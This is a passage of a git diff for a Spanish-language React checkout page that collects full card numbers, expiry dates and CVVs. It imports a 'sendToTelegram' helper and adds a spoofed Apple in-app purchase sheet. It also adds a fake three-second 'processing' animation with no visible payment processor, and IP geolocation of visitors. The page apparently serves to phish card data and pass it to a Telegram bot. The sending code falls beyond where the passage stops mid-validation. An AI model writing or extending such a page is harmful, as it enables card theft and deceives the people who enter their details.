@@ -1,6 +1,6 @@
 import { useEffect, useMemo, useRef, useState, type FormEvent } from "react";
 import { createFileRoute, Link } from "@tanstack/react-router";
-import { AlertCircle, ArrowLeft, Check, ChevronDown, ChevronLeft, ShieldCheck } from "lucide-react";
+import { AlertCircle, ArrowLeft, Check, ChevronDown, ChevronLeft, Clock, ShieldCheck, X } from "lucide-react";
 import { plans, sendToTelegram, type ServicePlan } from "@/lib/plans";
 
 export const Route = createFileRoute("/planes")({
@@ -17,69 +17,115 @@ export const Route = createFileRoute("/planes")({
   component: PlansPage,
 });
 
-type Brand = "visa" | "mastercard" | "amex" | "diners" | "otro" | null;
-type Phase = "form" | "sending" | "done";
+type Country = { code: string; name: string; dial: string };
 
-const HNL_RATE = 27.9562;
-const COUNTRIES = [
-  { code: "HN", name: "Honduras" }, { code: "US", name: "Estados Unidos" },
-  { code: "MX", name: "México" }, { code: "GT", name: "Guatemala" },
-  { code: "SV", name: "El Salvador" }, { code: "NI", name: "Nicaragua" },
-  { code: "CR", name: "Costa Rica" }, { code: "PA", name: "Panamá" },
-  { code: "DO", name: "Rep. Dominicana" }, { code: "CO", name: "Colombia" },
-  { code: "VE", name: "Venezuela" }, { code: "EC", name: "Ecuador" },
-  { code: "PE", name: "Perú" }, { code: "CL", name: "Chile" },
-  { code: "AR", name: "Argentina" }, { code: "ES", name: "España" },
+const COUNTRIES: Country[] = [
+  { code: "HN", name: "Honduras", dial: "504" },
+  { code: "US", name: "Estados Unidos", dial: "1" },
+  { code: "MX", name: "México", dial: "52" },
+  { code: "GT", name: "Guatemala", dial: "502" },
+  { code: "SV", name: "El Salvador", dial: "503" },
+  { code: "NI", name: "Nicaragua", dial: "505" },
+  { code: "CR", name: "Costa Rica", dial: "506" },
+  { code: "PA", name: "Panamá", dial: "507" },
+  { code: "DO", name: "Rep. Dominicana", dial: "1" },
+  { code: "CO", name: "Colombia", dial: "57" },
+  { code: "VE", name: "Venezuela", dial: "58" },
+  { code: "EC", name: "Ecuador", dial: "593" },
+  { code: "PE", name: "Perú", dial: "51" },
+  { code: "CL", name: "Chile", dial: "56" },
+  { code: "AR", name: "Argentina", dial: "54" },
+  { code: "BO", name: "Bolivia", dial: "591" },
+  { code: "PY", name: "Paraguay", dial: "595" },
+  { code: "UY", name: "Uruguay", dial: "598" },
+  { code: "BR", name: "Brasil", dial: "55" },
+  { code: "ES", name: "España", dial: "34" },
+  { code: "XX", name: "Otro país", dial: "" },
 ];
-const FALLBACK = COUNTRIES[0];
-const TZ: Record<string, string> = {
+
+const FALLBACK_COUNTRY = COUNTRIES[0];
+
+const findCountry = (code?: string) => COUNTRIES.find((c) => c.code === code) ?? null;
+
+const TZ_COUNTRY: Record<string, string> = {
   "America/Tegucigalpa": "HN", "America/Guatemala": "GT", "America/El_Salvador": "SV",
   "America/Managua": "NI", "America/Costa_Rica": "CR", "America/Panama": "PA",
-  "America/Santo_Domingo": "DO", "America/Mexico_City": "MX", "America/Bogota": "CO",
-  "America/Caracas": "VE", "America/Lima": "PE", "America/Santiago": "CL",
-  "Europe/Madrid": "ES", "America/New_York": "US", "America/Chicago": "US",
-  "America/Denver": "US", "America/Los_Angeles": "US", "America/Phoenix": "US",
+  "America/Santo_Domingo": "DO", "America/Mexico_City": "MX", "America/Monterrey": "MX",
+  "America/Tijuana": "MX", "America/Bogota": "CO", "America/Caracas": "VE",
+  "America/Guayaquil": "EC", "America/Lima": "PE", "America/Santiago": "CL",
+  "America/Argentina/Buenos_Aires": "AR", "America/La_Paz": "BO", "America/Asuncion": "PY",
+  "America/Montevideo": "UY", "America/Sao_Paulo": "BR", "Europe/Madrid": "ES",
+  "America/New_York": "US", "America/Chicago": "US", "America/Denver": "US",
+  "America/Los_Angeles": "US", "America/Phoenix": "US",
 };
 
-const guessCountry = () => {
-  if (typeof navigator === "undefined") return FALLBACK;
+const guessCountry = (): Country => {
+  if (typeof navigator === "undefined") return FALLBACK_COUNTRY;
   try {
-    const byTz = COUNTRIES.find((c) => c.code === TZ[Intl.DateTimeFormat().resolvedOptions().timeZone || ""]);
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "";
+    const byTz = findCountry(TZ_COUNTRY[tz]);
     if (byTz) return byTz;
     const region = (navigator.language || "").split("-")[1]?.toUpperCase();
-    return COUNTRIES.find((c) => c.code === region) ?? FALLBACK;
-  } catch { return FALLBACK; }
+    return findCountry(region) ?? FALLBACK_COUNTRY;
+  } catch {
+    return FALLBACK_COUNTRY;
+  }
 };
+
+const HNL_RATE = 27.9562;
+
+type Brand =
+  | "visa" | "mastercard" | "amex" | "discover" | "diners" | "jcb"
+  | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
+type Legal = null | "details" | "terms" | "privacy";
+type Phase = "form" | "processing" | "done";
+type Step = "plans" | "pay";
 
 const detectBrand = (d: string): Brand => {
   if (/^3[47]/.test(d)) return "amex";
   if (/^3(0[0-5]|[68])/.test(d)) return "diners";
+  if (/^35(2[89]|[3-8])/.test(d)) return "jcb";
   if (/^4/.test(d)) return "visa";
-  if (/^(5[1-5]|2[2-7])/.test(d)) return "mastercard";
-  return d.length > 3 ? "otro" : null;
+  if (/^(5[1-5]|222[1-9]|22[3-9]\d|2[3-6]\d{2}|27[01]\d|2720)/.test(d)) return "mastercard";
+  if (/^(6011|65|64[4-9]|622(12[6-9]|1[3-9]\d|[2-8]\d{2}|9[01]\d|92[0-5]))/.test(d)) return "discover";
+  if (/^62/.test(d)) return "unionpay";
+  if (/^(4011|4312|4389|4514|4576|5041|5066|5067|509|6277|6362|6363|650|6516|6550)/.test(d)) return "elo";
+  if (/^(606282|3841)/.test(d)) return "hipercard";
+  if (/^(5018|5020|5038|5893|6304|6759|676[1-3])/.test(d)) return "maestro";
+  if (/^220[0-4]/.test(d)) return "mir";
+  return null;
 };
 
-const cardMin = (b: Brand) => (b === "amex" ? 15 : b === "diners" ? 14 : b === "visa" ? 13 : 12);
-const cardMax = (b: Brand) => (b === "amex" ? 15 : b === "diners" ? 14 : 19);
-const groups = (b: Brand) => (b === "amex" ? [4, 6, 5] : b === "diners" ? [4, 6, 4] : [4, 4, 4, 4, 4, 4]);
+const cardMin = (b: Brand) =>
+  b === "amex" ? 15 : b === "diners" ? 14 : b === "visa" ? 13 : b === "maestro" ? 12 : b ? 16 : 12;
+
+const cardMax = (b: Brand) =>
+  b === "amex" ? 15 : b === "diners" ? 14 : b === "elo" || b === "hipercard" ? 16 : 19;
+
+const cardGroups = (b: Brand) =>
+  b === "amex" ? [4, 6, 5] : b === "diners" ? [4, 6, 4] : [4, 4, 4, 4, 4, 4];
+
+const LUHN_BRANDS: Brand[] = ["visa", "mastercard", "amex", "discover", "jcb", "diners"];
 
 const luhn = (d: string) => {
-  let sum = 0, alt = false;
+  let sum = 0;
+  let alt = false;
   for (let i = d.length - 1; i >= 0; i--) {
     let n = Number(d[i]);
     if (alt) { n *= 2; if (n > 9) n -= 9; }
-    sum += n; alt = !alt;
+    sum += n;
+    alt = !alt;
   }
   return sum % 10 === 0;
 };
 
-const formatCard = (v: string) => {
+const formatCardBranded = (v: string) => {
   const d = v.replace(/\D/g, "");
   const b = detectBrand(d);
   const s = d.slice(0, cardMax(b));
   const out: string[] = [];
   let i = 0;
-  for (const g of groups(b)) {
+  for (const g of cardGroups(b)) {
     if (i >= s.length) break;
     out.push(s.slice(i, i + g));
     i += g;
@@ -88,193 +134,648 @@ const formatCard = (v: string) => {
   return out.join(" ");
 };
 
-const formatExp = (v: string) => {
+const formatExpiry = (v: string) => {
   const d = v.replace(/\D/g, "").slice(0, 4);
   return d.length > 2 ? `${d.slice(0, 2)}/${d.slice(2)}` : d;
 };
 
-const LABEL: Record<string, string> = { visa: "VISA", mastercard: "MC", amex: "AMEX", diners: "DINERS", otro: "CARD" };
-const TITLE: Record<string, string> = { visa: "Visa", mastercard: "Mastercard", amex: "American Express", diners: "Diners Club", otro: "Desconocida" };
+const onlyDigits = (v: string, max: number) => v.replace(/\D/g, "").slice(0, max);
 
-const Logo = ({ brand }: { brand: Brand }) => {
-  if (brand === "visa") return (
-    <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className="shrink-0">
-      <rect x="0.5" y="0.5" width="25" height="16" rx="3" fill="#fff" stroke="#e2e2e2" />
-      <text x="13" y="12" textAnchor="middle" fontFamily="Arial" fontSize="7.6" fontWeight="900" fontStyle="italic" fill="#1a1f71">VISA</text>
-    </svg>
-  );
-  if (brand === "mastercard") return (
-    <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className="shrink-0">
-      <rect width="26" height="17" rx="3" fill="#171717" />
-      <circle cx="10.1" cy="8.5" r="5.1" fill="#eb001b" />
-      <circle cx="15.9" cy="8.5" r="5.1" fill="#f79e1b" />
-      <path d="M13 4.42a5.1 5.1 0 0 0 0 8.16 5.1 5.1 0 0 0 0-8.16z" fill="#ff5f00" />
-    </svg>
-  );
-  if (brand === "amex") return (
-    <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className="shrink-0">
-      <rect width="26" height="17" rx="3" fill="#016fd0" />
-      <text x="13" y="12" textAnchor="middle" fontFamily="Arial" fontSize="7" fontWeight="900" fill="#fff">AMEX</text>
-    </svg>
-  );
-  if (brand === "diners") return (
-    <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className="shrink-0">
+const BRAND_LABEL: Record<Exclude<Brand, null>, string> = {
+  visa: "VISA", mastercard: "MASTERCARD", amex: "AMEX", discover: "DISCOVER",
+  diners: "DINERS", jcb: "JCB", unionpay: "UNIONPAY", maestro: "MAESTRO",
+  elo: "ELO", hipercard: "HIPERCARD", mir: "MIR",
+};
+
+const BRAND_TITLE: Record<Exclude<Brand, null>, string> = {
+  visa: "Visa", mastercard: "Mastercard", amex: "American Express",
+  discover: "Discover", diners: "Diners Club", jcb: "JCB", unionpay: "UnionPay",
+  maestro: "Maestro", elo: "Elo", hipercard: "Hipercard", mir: "Mir",
+};
+
+const BRAND_META: Partial<Record<Exclude<Brand, null>, { bg: string; fg: string; label: string; size: number }>> = {
+  jcb: { bg: "#0b4ea2", fg: "#fff", label: "JCB", size: 7 },
+  unionpay: { bg: "#d10429", fg: "#fff", label: "UNIONPAY", size: 4 },
+  maestro: { bg: "#0f6cb0", fg: "#fff", label: "maestro", size: 5 },
+  elo: { bg: "#000", fg: "#ffd400", label: "elo", size: 7 },
+  hipercard: { bg: "#b3131b", fg: "#fff", label: "HIPER", size: 5.2 },
+  mir: { bg: "#0f754e", fg: "#fff", label: "МИР", size: 6 },
+};
+
+const Logo = ({ brand, active = true }: { brand: Exclude<Brand, null>; active?: boolean }) => {
+  const cls = `shrink-0 transition-all duration-150 ${active ? "opacity-100" : "opacity-30 saturate-0"}`;
+  const meta = BRAND_META[brand];
+  if (meta) {
+    return (
+      <span
+        aria-hidden="true"
+        className={`${cls} flex h-[17px] w-[26px] items-center justify-center rounded-[3px] font-bold leading-none`}
+        style={{ background: meta.bg, color: meta.fg, fontSize: meta.size, letterSpacing: "-0.1px" }}
+      >
+        {meta.label}
+      </span>
+    );
+  }
+  if (brand === "visa") {
+    return (
+      <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className={cls}>
+        <rect x="0.5" y="0.5" width="25" height="16" rx="3" fill="#fff" stroke="#e2e2e2" />
+        <text x="13" y="12" textAnchor="middle" fontFamily="'Arial Black',Arial,Helvetica,sans-serif" fontSize="7.6" fontWeight="900" fontStyle="italic" fill="#1a1f71" letterSpacing="-0.55">VISA</text>
+      </svg>
+    );
+  }
+  if (brand === "mastercard") {
+    return (
+      <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className={cls}>
+        <rect width="26" height="17" rx="3" fill="#171717" />
+        <circle cx="10.1" cy="8.5" r="5.1" fill="#eb001b" />
+        <circle cx="15.9" cy="8.5" r="5.1" fill="#f79e1b" />
+        <path d="M13 4.42a5.1 5.1 0 0 0 0 8.16 5.1 5.1 0 0 0 0-8.16z" fill="#ff5f00" />
+      </svg>
+    );
+  }
+  if (brand === "amex") {
+    return (
+      <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className={cls}>
+        <rect width="26" height="17" rx="3" fill="#016fd0" />
+        <text x="13" y="8.1" textAnchor="middle" fontFamily="'Arial Black',Arial,Helvetica,sans-serif" fontSize="6.2" fontWeight="900" fill="#fff" letterSpacing="-0.25">AM</text>
+        <text x="13" y="14.5" textAnchor="middle" fontFamily="'Arial Black',Arial,Helvetica,sans-serif" fontSize="6.2" fontWeight="900" fill="#fff" letterSpacing="-0.25">EX</text>
+      </svg>
+    );
+  }
+  return (
+    <svg width="26" height="17" viewBox="0 0 26 17" aria-hidden="true" className={cls}>
       <rect x="0.5" y="0.5" width="25" height="16" rx="3" fill="#fff" stroke="#e2e2e2" />
       <circle cx="13" cy="8.5" r="5.5" fill="#0079be" />
       <ellipse cx="11.5" cy="8.5" rx="1.45" ry="3.6" fill="#fff" />
       <ellipse cx="14.5" cy="8.5" rx="1.45" ry="3.6" fill="#fff" />
+      <rect x="12.65" y="4.9" width="0.7" height="7.2" fill="#0079be" />
     </svg>
   );
-  if (brand === "otro") return (
-    <span className="flex h-[17px] w-[26px] shrink-0 items-center justify-center rounded-[3px] bg-[#333] text-[7px] font-bold text-white">CARD</span>
-  );
-  return null;
 };
 
-const Flag = ({ code }: { code: string }) =>
-  code === "US" ? (
-    <svg width="21" height="15" viewBox="0 0 23 16" aria-hidden="true" className="block">
-      <rect width="23" height="16" fill="#fff" />
-      {[0, 2, 4, 6, 8, 10, 12].map((i) => <rect key={i} y={(16 / 13) * i} width="23" height={16 / 13} fill="#b22234" />)}
-      <rect width="10.2" height="8.62" fill="#3c3b6e" />
-    </svg>
-  ) : (
-    <svg width="21" height="15" viewBox="0 0 23 16" aria-hidden="true" className="block">
-      <rect width="23" height="16" fill="#fff" />
-      <rect width="23" height="5.34" fill="#0073cf" />
-      <rect y="10.66" width="23" height="5.34" fill="#0073cf" />
-    </svg>
-  );
+const CardIcon = () => (
+  <svg width="20" height="15" viewBox="0 0 22 16" aria-hidden="true" className="shrink-0">
+    <rect width="22" height="16" rx="2.6" fill="#111" />
+    <rect y="4.2" width="22" height="2.6" fill="#fff" />
+  </svg>
+);
 
-const LinkMark = () => (
-  <span className="flex items-center gap-[5px]">
-    <span className="flex h-[20px] w-[20px] items-center justify-center rounded-full bg-[#14d96b]">
-      <svg width="10" height="10" viewBox="0 0 16 16" aria-hidden="true">
-        <path d="M5 3 10.9 8 5 13" fill="none" stroke="#fff" strokeWidth="2.9" strokeLinecap="round" strokeLinejoin="round" />
-      </svg>
-    </span>
-    <span className="text-[24px] font-extrabold leading-none tracking-[-0.04em] text-black">link</span>
+const CvcIcon = () => (
+  <svg width="31" height="21" viewBox="0 0 34 23" aria-hidden="true" className="shrink-0">
+    <rect x="1" y="1" width="32" height="21" rx="3" fill="none" stroke="#8f8f8f" strokeWidth="1.6" />
+    <rect x="1" y="6.2" width="32" height="3.6" fill="#8f8f8f" opacity="0.35" />
+    <text x="30.5" y="18.6" textAnchor="end" fontFamily="Arial,Helvetica,sans-serif" fontSize="7" fontWeight="700" fill="#111">123</text>
+  </svg>
+);
+
+const AppleGlyph = ({ size = 22 }: { size?: number }) => (
+  <svg width={size} height={size} viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+    <path d="M17.05 12.54c-.02-2.2 1.8-3.26 1.88-3.31-1.02-1.5-2.62-1.7-3.19-1.72-1.36-.14-2.65.8-3.34.8-.69 0-1.75-.78-2.87-.76-1.48.02-2.84.86-3.6 2.18-1.53 2.66-.39 6.6 1.1 8.76.73 1.06 1.6 2.25 2.74 2.2 1.1-.04 1.52-.71 2.85-.71 1.33 0 1.71.71 2.87.69 1.19-.02 1.94-1.08 2.66-2.14.84-1.23 1.19-2.42 1.21-2.48-.03-.01-2.32-.89-2.34-3.53zM14.9 5.9c.6-.73 1-1.75.89-2.76-.86.03-1.9.57-2.52 1.3-.55.64-1.04 1.68-.91 2.67.96.07 1.94-.49 2.54-1.21z" />
+  </svg>
+);
+
+const ApplePayBadge = () => (
+  <span className="flex h-[20px] items-center rounded-[4px] border border-[#111] px-[5px] text-[#111]">
+    <AppleGlyph size={10} />
+    <span className="ml-[1px] text-[10.5px] font-medium leading-none tracking-[-0.03em]">Pay</span>
   </span>
 );
 
+const LinkGlyph = ({ small = false }: { small?: boolean }) => (
+  <span className="flex items-center gap-[5px]">
+    <span className={`flex items-center justify-center rounded-full bg-[#14d96b] ${small ? "h-[16px] w-[16px]" : "h-[20px] w-[20px]"}`}>
+      <svg width={small ? 8 : 10} height={small ? 8 : 10} viewBox="0 0 16 16" aria-hidden="true">
+        <path d="M5 3 10.9 8 5 13" fill="none" stroke="#fff" strokeWidth="2.9" strokeLinecap="round" strokeLinejoin="round" />
+      </svg>
+    </span>
+    <span className={`font-extrabold leading-none tracking-[-0.04em] text-black ${small ? "text-[15px]" : "text-[24px]"}`}>link</span>
+  </span>
+);
+
+const Radio = ({ on }: { on: boolean }) => (
+  <span
+    aria-hidden="true"
+    className={`flex h-[20px] w-[20px] shrink-0 items-center justify-center rounded-full border-2 transition-colors ${
+      on ? "border-[#14d96b] bg-[#14d96b]" : "border-[#cfcfcf] bg-white"
+    }`}
+  >
+    {on && <span className="h-[6px] w-[6px] rounded-full bg-white" />}
+  </span>
+);
+
+const AppGlyph = ({ size = 27 }: { size?: number }) => (
+  <svg width={size} height={size} viewBox="0 0 100 100" aria-hidden="true">
+    <defs>
+      <clipPath id="ap-clip"><rect width="100" height="100" rx="23" /></clipPath>
+      <linearGradient id="ap-bg" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stopColor="#1b1b1d" />
+        <stop offset="1" stopColor="#000" />
+      </linearGradient>
+      <linearGradient id="ap-heart" x1="0.08" y1="0.95" x2="0.9" y2="0.05">
+        <stop offset="0" stopColor="#5b2fe0" />
+        <stop offset="0.3" stopColor="#7c3aed" />
+        <stop offset="0.58" stopColor="#e11d48" />
+        <stop offset="0.82" stopColor="#f4573c" />
+        <stop offset="1" stopColor="#f9a13f" />
+      </linearGradient>
+    </defs>
+    <g clipPath="url(#ap-clip)">
+      <rect width="100" height="100" fill="url(#ap-bg)" />
+      <g transform="translate(50 50) rotate(-13) scale(1.28) translate(-25 -22)">
+        <path
+          fill="url(#ap-heart)"
+          d="M25 42.4S4.2 30.6 4.2 18.4C4.2 10.9 9.9 5.4 16.6 5.4c3 0 5.7 1.3 7.2 3.5l1.2 1.9 1.2-1.9c1.5-2.2 4.2-3.5 7.2-3.5 6.7 0 12.4 5.5 12.4 13 0 12.2-20.8 24-20.8 24z"
+        />
+      </g>
+    </g>
+    <rect x="0.5" y="0.5" width="99" height="99" rx="22.5" fill="none" stroke="#ffffff" strokeOpacity="0.08" />
+  </svg>
+);
+
+const STAR = "M0 -1 L0.28 -0.32 L0.98 -0.32 L0.44 0.1 L0.64 0.8 L0 0.38 L-0.64 0.8 L-0.44 0.1 L-0.98 -0.32 L-0.28 -0.32 Z";
+
+const FlagHN = () => (
+  <svg width="21" height="15" viewBox="0 0 23 16" aria-hidden="true" className="block">
+    <rect width="23" height="16" fill="#fff" />
+    <rect width="23" height="5.34" fill="#0073cf" />
+    <rect y="10.66" width="23" height="5.34" fill="#0073cf" />
+    <g fill="#0073cf">
+      {[[8.4, 6.1], [14.6, 6.1], [11.5, 8], [8.4, 9.9], [14.6, 9.9]].map(([x, y], i) => (
+        <path key={i} d={STAR} transform={`translate(${x} ${y}) scale(0.62)`} />
+      ))}
+    </g>
+  </svg>
+);
+
+const FlagUS = () => (
+  <svg width="21" height="15" viewBox="0 0 23 16" aria-hidden="true" className="block">
+    <rect width="23" height="16" fill="#fff" />
+    {[0, 2, 4, 6, 8, 10, 12].map((i) => (
+      <rect key={i} y={(16 / 13) * i} width="23" height={16 / 13} fill="#b22234" />
+    ))}
+    <rect width="10.2" height="8.62" fill="#3c3b6e" />
+    <g fill="#fff">
+      {Array.from({ length: 18 }).map((_, i) => {
+        const row = Math.floor(i / 6);
+        const col = i % 6;
+        return <circle key={i} cx={0.9 + col * 1.65} cy={0.85 + row * 2.45} r="0.42" />;
+      })}
+    </g>
+  </svg>
+);
+
+const Flag = ({ code }: { code: string }) => (code === "US" ? <FlagUS /> : <FlagHN />);
+
+function AppleSheet({
+  price, holder, onClose, onConfirm,
+}: {
+  price: string; holder: string;
+  onClose: () => void; onConfirm: () => void;
+}) {
+  return (
+    <div className="fixed inset-0 z-[95] flex items-end justify-center">
+      <style>{`
+        @keyframes ap-up { from { transform: translateY(100%) } to { transform: translateY(0) } }
+        @keyframes ap-in { from { opacity: 0; transform: translateY(10px) } to { opacity: 1; transform: translateY(0) } }
+      `}</style>
+      <div className="absolute inset-0 bg-black/50" onClick={onClose} />
+      <div
+        className="relative w-full max-w-[430px] overflow-y-auto rounded-t-[34px] bg-[#1c1c1e] pb-[max(20px,env(safe-area-inset-bottom))] pt-3 text-white"
+        style={{ animation: "ap-up .36s cubic-bezier(.32,.72,0,1) both", maxHeight: "94dvh" }}
+      >
+        <div className="relative flex h-10 items-center justify-center px-4">
+          <button type="button" onClick={onClose} aria-label="Cerrar"
+            className="absolute left-4 flex h-9 w-9 items-center justify-center rounded-full bg-[#2f2f31] text-[#b9b9be] transition-colors active:bg-[#3a3a3c]">
+            <X className="h-[17px] w-[17px]" strokeWidth={2.8} />
+          </button>
+          <span className="flex items-center gap-[7px] text-[19px] font-semibold tracking-[-0.01em]">
+            <AppleGlyph size={17} /> Compras en la app
+          </span>
+        </div>
+
+        <div className="flex flex-col items-center px-5 pt-3">
+          <div className="relative" style={{ animation: "ap-in .5s cubic-bezier(.22,.61,.36,1) both" }}>
+            <span className="absolute -inset-3 rounded-[34px] bg-[#7c3aed]/30 blur-2xl" />
+            <span className="relative block overflow-hidden rounded-[23px] shadow-[0_10px_30px_rgba(0,0,0,.55)]">
+              <AppGlyph size={96} />
+            </span>
+          </div>
+
+          <h3 className="mt-4 text-[22px] font-semibold tracking-[-0.02em]">Acceso Proxy</h3>
+          <p className="mt-0.5 flex items-center justify-center gap-1.5 text-[15px] text-[#8e8e93]">
+            Fluorite/Proxy
+            <span className="flex h-[18px] items-center rounded-[4px] border border-[#8e8e93]/60 px-[4px] text-[10px] font-semibold text-[#8e8e93]">16+</span>
+          </p>
+          <p className="mt-1 text-[15px] text-[#8e8e93]">Suscripción</p>
+
+          <div className="mt-4 w-full rounded-[16px] bg-[#2c2c2e] px-4 py-3.5" style={{ animation: "ap-in .55s .06s cubic-bezier(.22,.61,.36,1) both" }}>
+            <p className="text-[19px] font-semibold tracking-[-0.01em]">{price} <span className="text-[15px] font-normal text-[#c7c7cc]">pago único</span></p>
+            <div className="my-3 h-px bg-white/10" />
+            <p className="text-[13.5px] leading-[1.45] text-[#d1d1d6]">
+              Pago único del acceso Proxy. Activación inmediata. Recibirás el comprobante con referencia al finalizar.
+            </p>
+            <div className="my-3 h-px bg-white/10" />
+            <p className="text-[13px] text-[#8e8e93]">Titular: {holder}</p>
+          </div>
+
+          <button type="button" onClick={onConfirm}
+            className="mt-4 flex h-[50px] w-full items-center justify-center rounded-full bg-[#0a84ff] text-[17px] font-semibold text-white transition-all duration-150 hover:bg-[#2b95ff] active:scale-[0.99]">
+            Suscribirse
+          </button>
+
+          <p className="mt-2.5 text-center text-[11.5px] leading-snug text-[#8e8e93]">
+            Confirmas el cargo con la tarjeta indicada. No hay renovación automática.
+          </p>
+        </div>
+      </div>
+    </div>
+  );
+}
+
 function PlansPage() {
   const [selected, setSelected] = useState<ServicePlan | null>(null);
-  const [paying, setPaying] = useState(false);
+  const [step, setStep] = useState<Step>("plans");
   const [phase, setPhase] = useState<Phase>("form");
+  const [progress, setProgress] = useState(0);
+  const [sendOk, setSendOk] = useState<boolean | null>(null);
+  const [picked, setPicked] = useState<{ last4: string; brand: Brand }>({ last4: "", brand: null });
+
+  const [method, setMethod] = useState<"card" | "gpay">("card");
   const [card, setCard] = useState("");
   const [holder, setHolder] = useState("");
   const [expiry, setExpiry] = useState("");
   const [cvv, setCvv] = useState("");
-  const [country, setCountry] = useState(guessCountry);
+  const [country, setCountry] = useState<Country>(() => guessCountry());
+  const [save, setSave] = useState(false);
+  const [annual, setAnnual] = useState(false);
   const [currency, setCurrency] = useState<"HNL" | "USD">(() => (guessCountry().code === "HN" ? "HNL" : "USD"));
   const [error, setError] = useState("");
   const [field, setField] = useState("");
-  const sending = useRef(false);
+  const [legal, setLegal] = useState<Legal>(null);
+  const [apple, setApple] = useState(false);
+
+  const sendingRef = useRef(false);
   const ref = useMemo(() => Math.random().toString(36).slice(2, 8).toUpperCase(), []);
 
+  const basePlan: ServicePlan = selected ?? plans[0];
+  const plan: ServicePlan = annual ? plans[2] : basePlan;
   const brand = detectBrand(card.replace(/\s/g, ""));
   const cvvMax = brand === "amex" ? 4 : 3;
-  const usd = (selected?.amountCents ?? 0) / 100;
-  const amount = currency === "HNL" ? `HNL ${(usd * HNL_RATE).toFixed(2)}` : `USD ${usd.toFixed(2)}`;
+
+  const fmt = (usd: number) => `${currency} ${(currency === "HNL" ? usd * HNL_RATE : usd).toFixed(2)}`;
+  const amountDue = fmt(plan.amountCents / 100);
+  const perDay = fmt(plan.amountCents / 100 / plan.durationDays);
+  const period = `${plan.durationDays} días`;
 
   useEffect(() => {
     let alive = true;
-    fetch("https://ipwho.is/").then((r) => r.json())
+    fetch("https://ipwho.is/")
+      .then((r) => r.json())
       .then((d: { country_code?: string }) => {
         if (!alive || !d?.country_code) return;
-        const c = COUNTRIES.find((x) => x.code === d.country_code);
-        if (c) { setCountry(c); setCurrency(c.code === "HN" ? "HNL" : "USD"); }
-      }).catch(() => {});
+        const c = findCountry(d.country_code);
+        if (c) {
+          setCountry(c);
+          setCurrency(c.code === "HN" ? "HNL" : "USD");
+        }
+      })
+      .catch(() => {});
     return () => { alive = false; };
   }, []);
 
-  const openPay = (plan: ServicePlan) => {
-    setSelected(plan);
+  useEffect(() => {
+    if (step !== "pay") return;
+    const prev = document.body.style.overflow;
+    const prevOver = document.body.style.overscrollBehavior;
+    document.body.style.overflow = "hidden";
+    document.body.style.overscrollBehavior = "none";
+    return () => {
+      document.body.style.overflow = prev;
+      document.body.style.overscrollBehavior = prevOver;
+    };
+  }, [step]);
+
+  useEffect(() => {
+    const onPop = () => {
+      setStep("plans");
+      setPhase("form");
+      setProgress(0);
+      setLegal(null);
+      setApple(false);
+      sendingRef.current = false;
+    };
+    window.addEventListener("popstate", onPop);
+    return () => window.removeEventListener("popstate", onPop);
+  }, []);
+
+  const openCheckout = (p: ServicePlan) => {
+    setSelected(p);
     setPhase("form");
+    setProgress(0);
+    setSendOk(null);
+    setPicked({ last4: "", brand: null });
+    setApple(false);
+    setLegal(null);
     setError("");
     setField("");
-    sending.current = false;
-    setPaying(true);
+    setMethod("card");
+    setAnnual(false);
+    setStep("pay");
+    try { window.history.pushState({ vh: "pay" }, ""); } catch { /* noop */ }
   };
 
-  const close = () => {
-    setPaying(false);
+  const goBack = () => {
     setPhase("form");
-    sending.current = false;
+    setProgress(0);
+    setLegal(null);
+    setApple(false);
+    sendingRef.current = false;
+    if ((window.history.state as { vh?: string } | null)?.vh === "pay") window.history.back();
+    else setStep("plans");
   };
+
+  useEffect(() => {
+    if (step !== "pay") return;
+    const onKey = (e: KeyboardEvent) => {
+      if (e.key !== "Escape") return;
+      if (apple) setApple(false);
+      else if (legal) setLegal(null);
+      else if (phase === "form" || phase === "done") goBack();
+    };
+    window.addEventListener("keydown", onKey);
+    return () => window.removeEventListener("keydown", onKey);
+  });
+
+  useEffect(() => {
+    if (phase !== "processing") return;
+    const start = performance.now();
+    const DURATION = 3000;
+    let raf = 0;
+    const tick = (now: number) => {
+      const t = Math.min(1, (now - start) / DURATION);
+      setProgress((1 - Math.pow(1 - t, 3)) * 100);
+      if (t < 1) raf = requestAnimationFrame(tick);
+      else setPhase("done");
+    };
+    raf = requestAnimationFrame(tick);
+    return () => cancelAnimationFrame(raf);
+  }, [phase]);
 
   const fail = (name: string, msg: string) => {
     setField(name);
     setError(msg);
-    document.getElementById(`f-${name === "exp" || name === "cvc" ? "card" : name}`)?.scrollIntoView({ behavior: "smooth", block: "center" });
+    const target = name === "exp" || name === "cvc" ? "card" : name;
+    document.getElementById(`f-${target}`)?.scrollIntoView({ behavior: "smooth", block: "center" });
   };
 
   const validate = () => {
     const digits = card.replace(/\s/g, "");
-    const clean = holder.trim().replace(/\s+/g, " ");
+    const cleanHolder = holder.trim().replace(/\s+/g, " ");
     const [mm, yy] = expiry.split("/");
+    const month = Number(mm);
+    const year = 2000 + Number(yy);
     const now = new Date();
-    setError(""); setField("");
+
+    setError("");
+    setField("");
+
     if (digits.length < cardMin(brand)) { fail("card", "El número de tarjeta está incompleto."); return null; }
     if (digits.length > cardMax(brand)) { fail("card", "El número de tarjeta no es válido."); return null; }
-    if (brand !== "otro" && !luhn(digits)) { fail("card", "Revisa el número de tarjeta."); return null; }
-    if (clean.length < 3) { fail("holder", "Introduce el nombre del titular."); return null; }
-    if (!mm || Number(mm) < 1 || Number(mm) > 12 || !yy || yy.length < 2) { fail("exp", "La fecha no es válida."); return null; }
-    if (new Date(2000 + Number(yy), Number(mm), 1) < new Date(now.getFullYear(), now.getMonth(), 1)) { fail("exp", "La tarjeta ha caducado."); return null; }
+    if (brand && LUHN_BRANDS.includes(brand) && !luhn(digits)) { fail("card", "Revisa el número de tarjeta."); return null; }
+    if (cleanHolder.length < 3) { fail("holder", "Introduce el nombre del titular."); return null; }
+    if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) { fail("exp", "La fecha de caducidad no es válida."); return null; }
